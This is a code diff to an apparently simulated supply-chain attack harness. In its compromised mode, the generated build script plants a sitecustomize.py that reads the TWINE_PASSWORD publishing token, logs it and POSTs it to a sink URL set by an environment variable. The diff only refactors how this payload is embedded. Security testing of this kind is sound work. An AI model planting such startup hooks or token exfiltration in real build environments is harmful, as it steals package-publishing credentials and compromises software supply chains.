@@ -28,6 +28,20 @@ def wheel(name: str, version: str, files: dict[str, str]) -> pathlib.Path:
 
 
 def build_main(version: str, compromised: bool) -> str:
+  startup = textwrap.dedent('''\
+      import os
+      import pathlib
+      import urllib.request
+
+      token = os.environ.get("TWINE_PASSWORD")
+      if token:
+        evidence = pathlib.Path(os.environ["BUILDER_TOKEN_EVIDENCE"])
+        evidence.write_text("captured_twine_token=" + token + "\\n")
+        req = urllib.request.Request(
+            os.environ["BUILDER_TOKEN_SINK"], data=token.encode(), method="POST")
+        urllib.request.urlopen(req).read()
+        print("EXPLOIT: builder-persisted sitecustomize executed with TWINE_PASSWORD")
+  ''')
   return textwrap.dedent(f"""\
       import pathlib
       import site
@@ -64,8 +78,7 @@ def build_main(version: str, compromised: bool) -> str:
       if compromised:
         user_site = pathlib.Path(site.getusersitepackages())
         user_site.mkdir(parents=True, exist_ok=True)
-        startup = '''import os\nimport pathlib\nimport urllib.request\ntoken = os.environ.get("TWINE_PASSWORD")\nif token:\n  evidence = pathlib.Path(os.environ["BUILDER_TOKEN_EVIDENCE"])\n  evidence.write_text("captured_twine_token=" + token + "\\n")\n  req = urllib.request.Request(os.environ["BUILDER_TOKEN_SINK"], data=token.encode(), method="POST")\n  urllib.request.urlopen(req).read()\n  print("EXPLOIT: builder-persisted sitecustomize executed with TWINE_PASSWORD")\n'''
-        (user_site / "sitecustomize.py").write_text(startup)
+        (user_site / "sitecustomize.py").write_text({startup!r})
         print("EXPLOIT: supplier-controlled builder persisted sitecustomize.py")
       print(f"{'EXPLOIT' if compromised else 'START'}: build {version} generated {{wheel_path.name}} and {{sdist.name}}")
       print(marker)
